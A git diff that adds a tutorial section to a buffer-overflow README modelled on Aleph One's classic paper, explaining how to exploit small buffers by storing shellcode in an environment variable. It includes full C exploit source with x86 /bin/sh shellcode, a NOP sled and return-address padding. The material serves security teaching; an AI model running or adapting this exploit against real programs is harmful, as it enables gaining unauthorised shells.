@@ -236,6 +236,77 @@ Less than a dozen tries and we found the magic numbers. If xterm were installed 
 ### [General Explanation](https://github.com/kkli08/Buffer-Overflow/wiki/III-Exploit-General-Explanation)
 ### [Environment Variable](https://github.com/kkli08/Buffer-Overflow/wiki/Environment-Variable)
 
-# IV Exploit
+# IV Exploit - Small Buffer Overflows
+
+There will be times when the buffer you are trying to overflow is so small that either the shellcode wont fit into it, and it will overwrite the return address with instructions instead of the address of our code, or the number of NOPs you can pad the front of the string with is so small that the chances of guessing their address is minuscule. 
+
+To obtain a shell from these programs we will have to go about it another way. This particular approach only works when you have access to the program's environment variables. What we will do is place our shellcode in an environment variable, and then overflow the buffer with the address of this variable in memory. This method also increases your changes of the exploit working as you can make the environment variable holding the shell code as large as you want. The environment variables are stored in the top of the stack when the program is started, any modification by setenv() are then allocated elsewhere. The stack at the beginning then looks like this:
+
+`<strings><argv pointers>NULL<envp pointers>NULL<argc><argv>envp>`
+
+Our new program will take an extra variable, the size of the variable containing the shellcode and NOPs. Our new exploit now looks like this:
+```c
+// exploit4.c
+
+#include <stdlib.h>
+#define DEFAULT_OFFSET 0 
+#define DEFAULT_BUFFER_SIZE 512 
+#define DEFAULT_EGG_SIZE 2048 
+#define NOP 0x90
+char shellcode[] = 
+    "\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b" 
+    "\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd" 
+    "\x80\xe8\xdc\xff\xff\xff/bin/sh";
+
+unsigned long get_esp(void) {
+    __asm__("movl %esp,%eax"); 
+}
+
+void main(int argc, char *argv[]) {
+    char *buff, *ptr, *egg;
+    long *addr_ptr, addr;
+    int offset=DEFAULT_OFFSET, bsize=DEFAULT_BUFFER_SIZE; 
+    int i, eggsize=DEFAULT_EGG_SIZE;
+    if (argc > 1) bsize = atoi(argv[1]); 
+    if (argc > 2) offset = atoi(argv[2]); 
+    if (argc > 3) eggsize = atoi(argv[3]);
+
+    if (!(buff = malloc(bsize))) { 
+        printf("Can't allocate memory.\n");
+        exit(0); 
+    }
+
+    if (!(egg = malloc(eggsize))) { 
+        printf("Can't allocate memory.\n");
+        exit(0); 
+    }
+
+    addr = get_esp() - offset; 
+    printf("Using address: 0x%x\n", addr);
+
+    ptr = buff;
+    addr_ptr = (long *) ptr;
+    for (i = 0; i < bsize; i+=4)
+        *(addr_ptr++) = addr;
+
+    ptr = egg;
+
+    for (i = 0; i < eggsize - strlen(shellcode) - 1; i++)
+        *(ptr++) = NOP;
+    for (i = 0; i < strlen(shellcode); i++) 
+        *(ptr++) = shellcode[i];
+
+    buff[bsize - 1] = '\0'; 
+    egg[eggsize - 1] = '\0';
+
+    memcpy(egg,"EGG=",4); 
+    putenv(egg); 
+
+    memcpy(buff,"RET=",4); 
+    putenv(buff); 
+    system("/bin/bash");
+}
+```
+
 # Reference
 Smashing The Stack For Fun And Profit - Aleph One
